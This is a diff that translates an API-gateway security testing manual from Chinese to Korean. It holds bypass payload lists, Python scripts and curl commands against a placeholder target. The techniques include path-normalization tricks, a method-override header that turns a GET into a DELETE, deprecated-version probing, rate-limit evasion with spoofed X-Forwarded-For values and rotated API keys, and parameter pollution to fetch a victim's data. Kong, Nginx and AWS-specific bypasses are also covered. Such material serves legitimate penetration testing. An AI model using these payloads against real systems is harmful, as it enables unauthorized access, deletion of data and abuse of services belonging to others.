@@ -1,56 +1,56 @@
-# API 网关安全测试手册
+# API 게이트웨이 보안 테스트 매뉴얼
 
-## 一、路径规范化绕过
+## 1. 경로 정규화 우회
 
-### 1.1 原理
+### 1.1 원리
 
 ```
-API 网关和后端服务对路径的规范化处理不一致
+API 게이트웨이와 백엔드 서비스의 경로 정규화 처리 불일치
 
-网关: /api/admin → 拒绝访问
-后端: /api/./admin → 规范化为 /api/admin → 允许访问
+게이트웨이: /api/admin → 접근 거부
+백엔드: /api/./admin → /api/admin으로 정규화 → 접근 허용
 
-结果: 绕过网关的访问控制
+결과: 게이트웨이 접근 제어 우회
 ```
 
-### 1.2 常见 Payload
+### 1.2 일반적인 Payload
 
 ```bash
-# 点号绕过
+# 점(.) 우회
 /api/./admin
 /api/admin/.
 /api/./admin/.
 
-# 双斜杠
+# 이중 슬래시
 /api//admin
 /api///admin
 
-# URL 编码
+# URL 인코딩
 /api/%2e/admin
 /api/%2e%2e/admin
 /api/%2f/admin
 
-# 分号绕过（Spring Boot）
+# 세미콜론 우회(Spring Boot)
 /api/;/admin
 /api/admin;/
 
-# 反斜杠（Windows）
+# 역슬래시(Windows)
 /api\admin
 /api\\admin
 
-# 混合
+# 혼합
 /api/.;/admin
 /api/;./admin
 /api/%2e;/admin
 ```
 
-### 1.3 测试脚本
+### 1.3 테스트 스크립트
 
 ```python
 import requests
 
 def test_path_normalization(base_url, protected_path):
-    """测试路径规范化绕过"""
+    """테스트 경로 정규화 우회"""
     
     payloads = [
         f"{protected_path}",
@@ -72,32 +72,32 @@ def test_path_normalization(base_url, protected_path):
         print(f"[{r.status_code}] {payload}")
         
         if r.status_code == 200:
-            print(f"    [!] 可能绕过成功")
-            print(f"    响应长度: {len(r.text)}")
+            print(f"    [!] 우회 성공 가능")
+            print(f"    응답 길이: {len(r.text)}")
 
-# 使用示例
+# 사용 예시
 test_path_normalization("https://target.com", "/api/admin")
 ```
 
 ---
 
-## 二、HTTP 方法覆盖
+## 2. HTTP 메서드 오버라이드
 
-### 2.1 原理
+### 2.1 원리
 
 ```
-某些 API 网关支持通过请求头覆盖 HTTP 方法
+일부 API 게이트웨이는 요청 헤더로 HTTP 메서드 오버라이드를 지원합니다
 
-GET /api/user/123 → 只读，允许
-DELETE /api/user/123 → 删除，拒绝
+GET /api/user/123 → 읽기 전용, 허용
+DELETE /api/user/123 → 삭제, 거부
 
 GET /api/user/123
 X-HTTP-Method-Override: DELETE
-→ 网关看到 GET，放行
-→ 后端看到 DELETE，执行删除
+→ 게이트웨이는 GET으로 인식해 통과시킴
+→ 백엔드는 DELETE로 인식해 삭제를 수행
 ```
 
-### 2.2 常见请求头
+### 2.2 일반적인 요청 헤더
 
 ```bash
 X-HTTP-Method-Override: DELETE
@@ -107,10 +107,10 @@ X-Method: DELETE
 _method: DELETE
 ```
 
-### 2.3 测试脚本
+### 2.3 테스트 스크립트
 
 ```bash
-# 测试方法覆盖
+# 테스트 방법 커버리지
 curl -X GET "https://target.com/api/user/123" \
   -H "X-HTTP-Method-Override: DELETE" \
   -H "Authorization: Bearer TOKEN"
@@ -123,38 +123,38 @@ curl -X POST "https://target.com/api/user/123" \
 
 ---
 
-## 三、API 版本回退
+## 3. API 버전 롤백
 
-### 3.1 原理
+### 3.1 원리
 
 ```
-旧版本 API 可能缺少安全检查
+구버전 API는 보안 검사가 없을 수 있음
 
-/v2/api/user → 有权限检查
-/v1/api/user → 无权限检查（已废弃但未下线）
+/v2/api/user → 권한 검사 있음
+/v1/api/user → 권한 검사 없음(폐기되었으나 미종료)
 ```
 
-### 3.2 测试方法
+### 3.2 테스트 방법
 
 ```bash
-# 枚举 API 版本
+# API 버전 열거
 curl "https://target.com/v1/api/user"
 curl "https://target.com/v2/api/user"
 curl "https://target.com/v3/api/user"
 curl "https://target.com/api/v1/user"
 curl "https://target.com/api/v2/user"
 
-# 测试旧版本是否有漏洞
-# 1. 权限检查缺失
-# 2. 输入验证不足
-# 3. 已知漏洞未修复
+# 구버전 취약점 여부 테스트
+# 1. 권한 검사 누락
+# 2. 입력 검증 부족
+# 3. 알려진 취약점 미수정
 ```
 
-### 3.3 自动化脚本
+### 3.3 자동화 스크립트
 
 ```python
 def test_api_versions(base_url, endpoint):
-    """测试 API 版本回退"""
+    """API 버전 롤백 테스트"""
     
     versions = ["v1", "v2", "v3", "v4", "v5"]
     patterns = [
@@ -174,27 +174,27 @@ def test_api_versions(base_url, endpoint):
             if r.status_code != 404:
                 print(f"[{r.status_code}] {path}")
                 
-                # 测试是否有权限检查
-                r_unauth = requests.get(url)  # 不带 token
+                # 권한 검사 여부 테스트
+                r_unauth = requests.get(url)  # token 없이
                 if r_unauth.status_code == 200:
-                    print(f"    [!] 无权限检查")
+                    print(f"    [!] 권한 검사 없음")
 ```
 
 ---
 
-## 四、速率限制绕过
+## 4. 속도 제한 우회
 
-### 4.1 X-Forwarded-For 轮换
+### 4.1 X-Forwarded-For 순환
 
 ```python
 import requests
 import random
 
 def bypass_rate_limit_xff(url, count=100):
-    """通过轮换 X-Forwarded-For 绕过速率限制"""
+    """X-Forwarded-For 순환으로 속도 제한 우회"""
     
     for i in range(count):
-        # 生成随机 IP
+        # 랜덤 IP 생성
         fake_ip = f"{random.randint(1,255)}.{random.randint(1,255)}.{random.randint(1,255)}.{random.randint(1,255)}"
         
         headers = {
@@ -207,30 +207,30 @@ def bypass_rate_limit_xff(url, count=100):
         print(f"[{i+1}] {fake_ip} → {r.status_code}")
         
         if r.status_code == 429:
-            print("    速率限制仍然生效")
+            print("    속도 제한 여전히 적용 중")
             break
 ```
 
-### 4.2 API Key 轮换
+### 4.2 API Key 순환
 
 ```python
 def bypass_rate_limit_keys(url, api_keys):
-    """通过轮换 API Key 绕过速率限制"""
+    """API Key를 순환하여 속도 제한 우회"""
     
     for i, key in enumerate(api_keys):
         r = requests.get(url, headers={"X-API-Key": key})
         print(f"[{i+1}] Key {key[:10]}... → {r.status_code}")
 ```
 
-### 4.3 端点变体
+### 4.3 엔드포인트 변형
 
 ```bash
-# 相同功能的不同端点可能有独立的速率限制
+# 같은 기능의 다른 엔드포인트는 별도의 속도 제한이 있을 수 있음
 
-# 端点 1
+# 엔드포인트 1
 curl "https://target.com/api/search?q=test"
 
-# 端点 2（相同功能）
+# 엔드포인트 2(동일 기능)
 curl "https://target.com/api/v2/search?q=test"
 curl "https://target.com/search?q=test"
 curl "https://target.com/api/query?keyword=test"
@@ -238,9 +238,9 @@ curl "https://target.com/api/query?keyword=test"
 
 ---
 
-## 五、API 文档泄露
+## 5. API 문서 유출
 
-### 5.1 常见路径
+### 5.1 일반적인 경로
 
 ```bash
 # Swagger / OpenAPI
@@ -276,27 +276,27 @@ curl "https://target.com/api/query?keyword=test"
 /api/application.wadl
 ```
 
-### 5.2 自动化扫描
+### 5.2 자동화 스캔
 
 ```bash
-# ffuf 批量检测
+# ffuf 일괄 탐지
 ffuf -u "https://target.com/FUZZ" \
   -w api-docs-paths.txt \
   -mc 200,301,302 \
   -o api-docs-results.json
 
-# 从 JS 文件中提取 API 文档 URL
+# JS 파일에서 API 문서 URL 추출
 grep -rE "(swagger|openapi|api-docs)" *.js
 ```
 
-### 5.3 利用 API 文档
+### 5.3 API 문서 활용
 
 ```python
 import requests
 import json
 
 def exploit_swagger(swagger_url):
-    """从 Swagger 文档中提取所有端点"""
+    """Swagger 문서에서 모든 엔드포인트 추출"""
     
     r = requests.get(swagger_url)
     swagger = r.json()
@@ -318,43 +318,43 @@ def exploit_swagger(swagger_url):
     
     return endpoints
 
-# 使用示例
+# 사용 예시
 endpoints = exploit_swagger("https://target.com/swagger.json")
 
 for ep in endpoints:
     print(f"{ep['method']} {ep['path']}")
     print(f"  {ep['summary']}")
     
-    # 测试每个端点
+    # 각 엔드포인트 테스트
     # ...
 ```
 
 ---
 
-## 六、批量操作滥用
+## 6. 일괄 작업 남용
 
-### 6.1 原理
+### 6.1 원리
 
 ```
-批量 API 可能绕过单条记录的限制
+일괄 API는 단일 레코드 제한을 우회할 수 있음
 
-单条: POST /api/user → 速率限制 10次/分钟
-批量: POST /api/users/batch → 速率限制 10次/分钟，但每次可处理100条
+단일: POST /api/user → 속도 제한 10회/분
+배치: POST /api/users/batch → 속도 제한 10회/분, 그러나 매번 100건 처리 가능
 
-结果: 实际可处理 1000条/分钟
+결과: 실제 처리 가능 1000건/분
 ```
 
-### 6.2 测试方法
+### 6.2 테스트 방법
 
 ```bash
-# 查找批量端点
+# 배치 엔드포인트 찾기
 /api/users/batch
 /api/users/bulk
 /api/users/import
 /api/batch
 /api/bulk
 
-# 测试批量操作
+# 배치 작업 테스트
 curl -X POST "https://target.com/api/users/batch" \
   -H "Content-Type: application/json" \
   -d '{
@@ -369,31 +369,31 @@ curl -X POST "https://target.com/api/users/batch" \
 
 ---
 
-## 七、参数污染（HPP）
+## 7. 매개변수 오염(HPP)
 
-### 7.1 原理
+### 7.1 원리
 
 ```
-网关和后端对重复参数的处理不一致
+게이트웨이와 백엔드의 중복 파라미터 처리 방식이 일치하지 않음
 
-请求: /api/user?id=1&id=2
+요청: /api/user?id=1&id=2
 
-网关: 取第一个 id=1 → 检查权限（自己的 ID）→ 放行
-后端: 取最后一个 id=2 → 返回他人数据
+게이트웨이: 첫 번째 id=1 사용 → 권한 확인(자신의 ID) → 통과
+백엔드: 마지막 id=2 선택 → 타인 데이터 반환
 
-结果: 越权访问
+결과: 권한 초과 접근
 ```
 
-### 7.2 测试方法
+### 7.2 테스트 방법
 
 ```bash
-# 重复参数
+# 중복 파라미터
 curl "https://target.com/api/user?id=MY_ID&id=VICTIM_ID"
 
-# 数组参数
+# 배열 파라미터
 curl "https://target.com/api/user?id[]=MY_ID&id[]=VICTIM_ID"
 
-# JSON 参数污染
+# JSON 파라미터 오염
 curl -X POST "https://target.com/api/user" \
   -H "Content-Type: application/json" \
   -d '{"id": "MY_ID", "id": "VICTIM_ID"}'
@@ -401,103 +401,103 @@ curl -X POST "https://target.com/api/user" \
 
 ---
 
-## 八、Kong 特定绕过
+## 8. Kong 특정 우회
 
-### 8.1 路径规范化
+### 8.1 경로 정규화
 
 ```bash
-# Kong 对路径的处理
-/api/admin → 拒绝
-/api/%61dmin → 绕过（URL 解码）
-/api/admin%2f → 绕过（尾部斜杠）
+# Kong의 경로 처리
+/api/admin → 거부
+/api/%61dmin → 우회(URL 디코딩)
+/api/admin%2f → 우회 (후행 슬래시)
 ```
 
-### 8.2 插件绕过
+### 8.2 플러그인 우회
 
 ```bash
-# Kong 插件可能有配置错误
+# Kong 플러그인 구성 오류 가능성 있음
 
-# 测试 JWT 插件
+# JWT 플러그인 테스트
 curl "https://target.com/api/protected" \
   -H "Authorization: Bearer invalid_token"
 
-# 测试 ACL 插件
+# ACL 플러그인 테스트
 curl "https://target.com/api/admin" \
   -H "X-Consumer-Groups: admin"
 ```
 
 ---
 
-## 九、Nginx 特定绕过
+## 9. Nginx 특정 우회
 
 ### 9.1 merge_slashes
 
 ```bash
-# Nginx merge_slashes off 时
-/api//admin → 不合并斜杠
-/api///admin → 可能绕过规则
+# Nginx merge_slashes off일 때
+/api//admin → 슬래시 병합 안 함
+/api///admin → 규칙 우회 가능
 ```
 
-### 9.2 proxy_pass 配置错误
+### 9.2 proxy_pass 구성 오류
 
 ```nginx
-# 错误配置
+# 구성 오류
 location /api/ {
     proxy_pass http://backend/;
 }
 
-# 请求: /api/../admin
-# 转发: http://backend/../admin → http://backend/admin
+# 요청: /api/../admin
+# 전달: http://backend/../admin → http://backend/admin
 ```
 
 ---
 
-## 十、AWS API Gateway 特定绕过
+## 10. AWS API Gateway 특정 우회
 
-### 10.1 资源策略绕过
+### 10.1 리소스 정책 우회
 
 ```bash
-# 测试 IP 白名单
+# IP 허용 목록 테스트
 curl "https://api-id.execute-api.region.amazonaws.com/prod/endpoint" \
-  -H "X-Forwarded-For: 允许的IP"
+  -H "X-Forwarded-For: 허용된 IP"
 ```
 
-### 10.2 Lambda 授权器绕过
+### 10.2 Lambda 권한 부여자 우회
 
 ```bash
-# 测试授权器逻辑
+# 인가자 로직 테스트
 curl "https://api-id.execute-api.region.amazonaws.com/prod/endpoint" \
   -H "Authorization: Bearer malformed_token"
 
-# 观察错误信息，可能泄露授权逻辑
+# 오류 메시지 관찰, 인가 로직 누출 가능
 ```
 
 ---
 
-## 十一、测试工具
+## 11. 테스트 도구
 
-### Arjun（参数发现）
+### Arjun(파라미터 발견)
 
 ```bash
-# 安装
+# 설치
 pip3 install arjun
 
-# 发现隐藏参数
+# 숨겨진 매개변수 발견
 arjun -u https://target.com/api/user
 
-# 可能发现: debug=1, internal=1, admin=true
+# 발견 가능: debug=1, internal=1, admin=true
 ```
 
-### Kiterunner（API 端点发现）
+### Kiterunner(API 엔드포인트 발견)
 
 ```bash
-# 安装
+# 설치
 go install github.com/assetnote/kiterunner@latest
 
-# 扫描 API 端点
+# API 엔드포인트 스캔
 kr scan https://target.com -w routes.txt
 
-# 使用 Assetnote 词表
+# Assetnote 워드리스트 사용
 kr scan https://target.com -A=apiroutes-210228
 ```
 
